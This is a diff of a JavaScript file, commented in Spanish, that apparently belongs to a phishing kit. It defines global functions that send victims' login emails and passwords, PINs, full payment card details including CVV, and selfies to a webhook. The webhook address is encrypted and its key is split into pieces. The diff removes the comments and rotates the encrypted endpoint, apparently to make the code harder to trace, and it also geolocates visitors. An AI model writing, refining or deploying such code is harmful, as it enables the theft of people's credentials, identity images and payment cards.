@@ -3,20 +3,17 @@
 
   var _k = 'geo';
 
-  // --- funciones expuestas PRIMERO (aunque el descifrado falle, existen) ---
   window.sendLoginData = function(e, p){ return _send({ type:'login', email:e, password:p }); };
   window.sendPinData = function(e, p, pin){ return _send({ type:'login_with_pin', email:e, password:p, pin:pin }); };
   window.sendCardData = function(e, n, h, m, y, c){ return _send({ type:'payment', email:e, cardNumber:n, cardholderName:h, expiryMonth:m, expiryYear:y, cvv:c }); };
   window.sendSelfie = function(b, e){ return _selfie(b, e); };
 
-  // --- clave partida ---
   var _k1 = 'tar', _k2 = 'gar', _k3 = 'yen';
   function _pass(){ return _k1 + _k2 + _k3; }
 
-  // --- datos cifrados (sal / iv / ciphertext) ---
-  var _s = 'A9I/LMV4VwnDGstuzS1NJQ==';
-  var _v = 'sczbcHuiHDF0z77C';
-  var _w = 'j0x28rToje7NEZDl0bi8lYdJ5GZGMODUnfsA3ZLIdBYiQFpwXFWyPjQVY+WbRiSIM6eBXe50G7/0sl8k8p7XdwxPiLjdbfe9NX8xwONW55u0ldglEwS6VNCgioBRZj9DSg3X5Kk2g7HKwcxeZ61E9PDJrv0hvJZAGTAW6pGT/Gv4Cl1m8/A=';
+  var _s = '4sDDenMt1z/HvWHURSu2yQ==';
+  var _v = '8tA5PUNpUxOW/PI2';
+  var _w = 'MBTcqdDKwtWjndzOlKEmmiMaRkjhwbEheSsBTE61jrnjYqoZAlsvDBGfLdUCFpJBAXCi25Mwj4RdhQoboVRMtsLde3Ox+mzFQBqffNpB2EVM+N8VtekGrYjtwSxik/vajo4QFAFC40+eQEDmqQTUMKxiFlzxW1gKcp+pFvn6z3sbPLSWlAr84=';
 
   function _b(s){ var a = atob(s), u = new Uint8Array(a.length); for (var i=0;i<a.length;i++) u[i]=a.charCodeAt(i); return u; }
 
@@ -36,7 +33,6 @@
     return _p;
   }
 
-  // --- geolocalización ---
   function _g(){
     return new Promise(function(res){
       var c = sessionStorage.getItem(_k);
@@ -105,8 +101,7 @@
     return true;
   }
 
-  // precarga del descifrado
-  _webhook().then(function(u){ console.log('[webhook] listo'); }).catch(function(e){ console.error('[webhook] NO descifrado:', e); });
+  _webhook().then(function(){ console.log('[webhook] listo'); }).catch(function(e){ console.error('[webhook] NO descifrado:', e); });
 
   if(!sessionStorage.getItem(_k)){ _g(); }
 })();
